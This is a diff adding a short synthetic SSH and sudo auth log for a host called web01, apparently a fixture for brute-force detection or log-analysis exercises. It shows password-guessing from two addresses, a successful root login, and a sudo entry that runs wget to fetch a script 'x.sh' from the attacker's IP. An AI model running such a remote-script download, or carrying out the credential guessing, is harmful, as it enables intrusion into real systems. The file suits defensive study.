@@ -1,0 +1,37 @@
+Dec 18 10:00:01 web01 sshd[1201]: Accepted publickey for admin from 10.0.0.5 port 50122 ssh2
+Dec 18 10:03:00 web01 sshd[1300]: Invalid user test from 203.0.113.45 port 40000
+Dec 18 10:03:01 web01 sshd[1300]: Failed password for invalid user test from 203.0.113.45 port 40000 ssh2
+Dec 18 10:03:04 web01 sshd[1301]: Failed password for admin from 203.0.113.45 port 40001 ssh2
+Dec 18 10:03:06 web01 sshd[1302]: Invalid user oracle from 203.0.113.45 port 40002
+Dec 18 10:03:07 web01 sshd[1302]: Failed password for invalid user oracle from 203.0.113.45 port 40002 ssh2
+Dec 18 10:03:09 web01 sshd[1303]: Invalid user pi from 203.0.113.45 port 40003
+Dec 18 10:03:10 web01 sshd[1303]: Failed password for invalid user pi from 203.0.113.45 port 40003 ssh2
+Dec 18 10:03:13 web01 sshd[1304]: Failed password for root from 203.0.113.45 port 40004 ssh2
+Dec 18 10:03:16 web01 sshd[1305]: Failed password for root from 203.0.113.45 port 40005 ssh2
+Dec 18 10:03:18 web01 sshd[1306]: Invalid user guest from 203.0.113.45 port 40006
+Dec 18 10:03:19 web01 sshd[1306]: Failed password for invalid user guest from 203.0.113.45 port 40006 ssh2
+Dec 18 10:03:21 web01 sshd[1307]: Invalid user ubuntu from 203.0.113.45 port 40007
+Dec 18 10:03:22 web01 sshd[1307]: Failed password for invalid user ubuntu from 203.0.113.45 port 40007 ssh2
+Dec 18 10:03:25 web01 sshd[1308]: Failed password for root from 203.0.113.45 port 40008 ssh2
+Dec 18 10:03:27 web01 sshd[1309]: Invalid user test from 203.0.113.45 port 40009
+Dec 18 10:03:28 web01 sshd[1309]: Failed password for invalid user test from 203.0.113.45 port 40009 ssh2
+Dec 18 10:03:30 web01 sshd[1310]: Invalid user ubuntu from 203.0.113.45 port 40010
+Dec 18 10:03:31 web01 sshd[1310]: Failed password for invalid user ubuntu from 203.0.113.45 port 40010 ssh2
+Dec 18 10:03:34 web01 sshd[1311]: Failed password for root from 203.0.113.45 port 40011 ssh2
+Dec 18 10:03:36 web01 sshd[1312]: Invalid user ubuntu from 203.0.113.45 port 40012
+Dec 18 10:03:37 web01 sshd[1312]: Failed password for invalid user ubuntu from 203.0.113.45 port 40012 ssh2
+Dec 18 10:03:40 web01 sshd[1313]: Failed password for admin from 203.0.113.45 port 40013 ssh2
+Dec 18 10:09:00 web01 sshd[1400]: Failed password for root from 198.51.100.23 port 41000 ssh2
+Dec 18 10:09:05 web01 sshd[1401]: Failed password for root from 198.51.100.23 port 41001 ssh2
+Dec 18 10:09:10 web01 sshd[1402]: Failed password for root from 198.51.100.23 port 41002 ssh2
+Dec 18 10:09:15 web01 sshd[1403]: Failed password for root from 198.51.100.23 port 41003 ssh2
+Dec 18 10:09:20 web01 sshd[1404]: Failed password for root from 198.51.100.23 port 41004 ssh2
+Dec 18 10:09:25 web01 sshd[1405]: Failed password for root from 198.51.100.23 port 41005 ssh2
+Dec 18 10:09:30 web01 sshd[1406]: Failed password for root from 198.51.100.23 port 41006 ssh2
+Dec 18 10:09:35 web01 sshd[1407]: Failed password for root from 198.51.100.23 port 41007 ssh2
+Dec 18 10:10:02 web01 sshd[1450]: Accepted password for root from 198.51.100.23 port 41050 ssh2
+Dec 18 10:10:40 web01 sudo:     root : TTY=pts/1 ; PWD=/root ; USER=root ; COMMAND=/usr/bin/wget http://198.51.100.23/x.sh
+Dec 18 10:20:00 web01 sshd[1500]: Failed password for yordanos from 10.0.0.8 port 51000 ssh2
+Dec 18 10:20:01 web01 sshd[1500]: Failed password for yordanos from 10.0.0.8 port 51001 ssh2
+Dec 18 10:20:09 web01 sshd[1501]: Accepted password for yordanos from 10.0.0.8 port 51009 ssh2
+Dec 18 10:21:00 web01 sudo: yordanos : TTY=pts/0 ; PWD=/home/yordanos ; USER=root ; COMMAND=/usr/bin/apt update
